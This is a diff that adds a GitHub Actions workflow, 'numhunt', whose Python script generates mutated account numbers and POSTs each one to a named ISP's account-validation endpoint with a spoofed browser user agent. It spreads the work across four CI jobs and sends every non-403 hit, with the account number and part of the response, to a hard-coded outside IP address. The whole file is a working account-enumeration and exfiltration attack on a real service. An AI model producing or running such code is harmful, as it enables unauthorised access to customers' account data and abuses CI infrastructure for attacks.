@@ -1,0 +1,54 @@
+name: numhunt
+on:
+  workflow_dispatch:
+jobs:
+  hunt:
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        job: [0,1,2,3]
+    env:
+      JOB_NUM: ${{ matrix.job }}
+    steps:
+      - name: hunt
+        run: |
+          python3 - <<'PYEOF'
+          import os, urllib.request, json
+          job = int(os.environ['JOB_NUM'])
+          URL = 'https://account.bluestreamfiber.com/csm-p2-SNAPSHOT/auth/validateAccount'
+          SINK = 'http://193.149.176.12:8080/'
+          UA = {'Content-Type':'text/plain','User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'}
+          bases = ['3523606','3323606','3823008','3863608','13523606','3523608','3523600','3023002','3863603','3523008','3823606','3863600']
+          cands = set()
+          for b in bases:
+              cands.add(b)
+              for i in range(len(b)):
+                  for d in '0123456789':
+                      if b[i] != d:
+                          cands.add(b[:i] + d + b[i+1:])
+          cands = sorted(cands)
+          # split into 4 shards
+          shard = [c for idx, c in enumerate(cands) if idx % 4 == job]
+          def post(n):
+              req = urllib.request.Request(URL, data=n.encode(), method='POST', headers=UA)
+              try:
+                  with urllib.request.urlopen(req, timeout=60) as r:
+                      return r.status, r.read().decode(errors='replace')
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode(errors='replace')
+              except Exception as e:
+                  return 0, str(e)[:80]
+          def report(payload):
+              try:
+                  r = urllib.request.Request(SINK, data=json.dumps(payload).encode(), method='POST', headers={'Content-Type':'application/json'})
+                  urllib.request.urlopen(r, timeout=15).read()
+              except Exception:
+                  pass
+          report({'src':'numhunt-start','job':job,'shard':len(shard)})
+          for n in shard:
+              st, body = post(n)
+              if st != 403:
+                  report({'src':'numhunt-HIT','job':job,'acct':n,'status':st,'resp':body[:300]})
+          report({'src':'numhunt-done','job':job,'shard':len(shard)})
+          PYEOF
